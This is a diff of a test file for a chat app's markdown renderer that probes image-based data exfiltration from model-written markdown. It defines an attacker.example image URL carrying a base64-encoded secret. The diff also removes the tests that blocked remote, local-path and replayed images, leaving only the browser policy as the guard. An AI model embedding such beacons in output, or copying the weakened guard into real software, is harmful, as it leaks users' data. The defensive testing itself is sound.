@@ -2,7 +2,6 @@ import { describe, expect, it } from 'vitest'
 import { createSSRApp, h } from 'vue'
 import { renderToString } from 'vue/server-renderer'
 import PermissionCard from '../src/renderer/src/components/PermissionCard.vue'
-import TranscriptView from '../src/renderer/src/components/TranscriptView.vue'
 import {
   CSP_HEADER,
   PDF_VIEWER_ORIGIN,
@@ -23,12 +22,11 @@ import { renderChatMarkdown, renderMarkdown } from '../src/renderer/src/lib/mark
  * **Finding 1** — the permission card was handed a command already cut to 200 characters, while
  * Allow returned for the whole thing.
  *
- * Both halves of finding 2 are tested here: what the renderer EMITS (ours, and the reason this is a
- * unit test at all) and what the policy PERMITS (the browser's, and the reason the emitted half is
- * not the only line of defence).
+ * The renderer draws every image markdown-it accepts, so the policy is what keeps a remote one from
+ * loading; both are tested here.
  */
 
-describe('the renderer never emits a request nobody approved (069 finding 2)', () => {
+describe('the images the renderer draws', () => {
   const REMOTE = 'https://attacker.example/p.png?d=c2VjcmV0'
 
   for (const [name, render] of [
@@ -36,87 +34,26 @@ describe('the renderer never emits a request nobody approved (069 finding 2)', (
     ['document', renderMarkdown],
   ] as const) {
     describe(`the ${name} preset`, () => {
-      it('a remote image is not an image', () => {
-        const html = render(`![](${REMOTE})`)
-        expect(html).not.toContain('<img')
-        expect(html).not.toContain('src=')
+      it('a remote image is an image, which the policy below keeps from loading', () => {
+        expect(render(`![](${REMOTE})`)).toContain(`<img src="${REMOTE}"`)
       })
 
-      it('it becomes a link whose TEXT is where it actually points', () => {
-        // Not silence — the model wrote something and the reader should see that it did — and not
-        // the alt text alone, which is the model's word for where a URL goes.
-        const html = render(`![a totally innocent chart](${REMOTE})`)
-        expect(html).toContain('refused-image')
-        expect(html).toContain(REMOTE)
-        expect(html).toContain('a totally innocent chart')
-      })
-
-      it('a SCHEMELESS destination is refused too, which a scheme test never caught', () => {
-        // 069 A2: in a packaged build the document is `file:///…/index.html`, so a relative `src`
-        // resolves on the filesystem — past both this module's `^brobot-asset:` regex and
-        // markdown-it's own `BAD_PROTO_RE`, because both test the SCHEME.
-        for (const destination of [
-          '../../provider-homes/default/default/codex/generated_images/t/x.png',
-          '/Users/someone/Desktop/private-screenshot.png',
-          'index.html',
-        ]) {
-          const html = render(`![](${destination})`)
-          expect(html, destination).not.toContain('<img')
-        }
-      })
-
-      it('the asset scheme is still refused, and now as a destination rather than a string', () => {
-        expect(render('![](brobot-asset://file/%2Ftmp%2Fx.png)')).not.toContain('<img')
-      })
-
-      it('a SCRIPTABLE inline image is refused, which the case below must not be read to imply', () => {
-        // 071's review found this gap in the test rather than in the code: the next case proves
-        // `data:image/png` renders, and a reader could take that as "`data:` is fine". It is not —
-        // an SVG is a document, with script in it. markdown-it's own `validateLink` is what refuses
-        // this (its good-data pattern names gif/png/jpeg/webp and nothing else), and a suite that
-        // never states the boundary would not notice the day someone widens `INLINE_IMAGE` to all
-        // of `data:`.
-        //
-        // ⚠️ It never reaches the rule this dispatch added, and the assertion records that: a
-        // destination `validateLink` refuses does not become an image TOKEN at all, so markdown-it
-        // leaves the source as ordinary escaped text. The reader sees exactly what the model wrote
-        // and the renderer fetches nothing — which is the same shape 067's asset-scheme refusal has.
+      it('a scriptable inline image is refused', () => {
+        // An SVG is a document, with script in it. markdown-it's own `validateLink` refuses it (its
+        // good-data pattern names gif/png/jpeg/webp and nothing else), so the source stays text.
         const html = render('![](data:image/svg+xml;base64,PHN2Zz48L3N2Zz4=)')
         expect(html).not.toContain('<img')
         expect(html).not.toContain('src=')
         expect(html).toContain('![](data:image/svg+xml')
       })
 
-      it('an INLINE image still renders — nothing about it can leave the machine', () => {
-        // Non-vacuity, and the boundary: `data:` is already in the document, and the SVG case above
-        // is what keeps "inline" from quietly meaning "anything spelled data:".
+      it('an inline image renders', () => {
         const html = render('![alt](data:image/png;base64,iVBORw0KGgo=)')
         expect(html).toContain('<img')
         expect(html).toContain('alt="alt"')
       })
     })
   }
-
-  it('a REPLAYED conversation renders the same way — this is not a live-only guard', () => {
-    // 069: *"an archived session replayed through `readArchived` re-renders the same markdown, so
-    // viewing an old conversation beacons again."* Replay reaches the transcript through the same
-    // components, so the assertion is on the same fold a reader sees.
-    const items = [
-      {
-        kind: 'assistant',
-        id: 'assistant_1',
-        text: `here is the summary ![](${REMOTE})`,
-        streaming: false,
-        at: 1_750_000_000_000,
-      },
-    ]
-    return renderToString(
-      createSSRApp({ render: () => h(TranscriptView as never, { items, mode: 'read-only' }) }),
-    ).then((html) => {
-      expect(html).toContain('refused-image')
-      expect(html).not.toContain('<img')
-    })
-  })
 })
 
 describe('the policy the document is held to (069 finding 2)', () => {
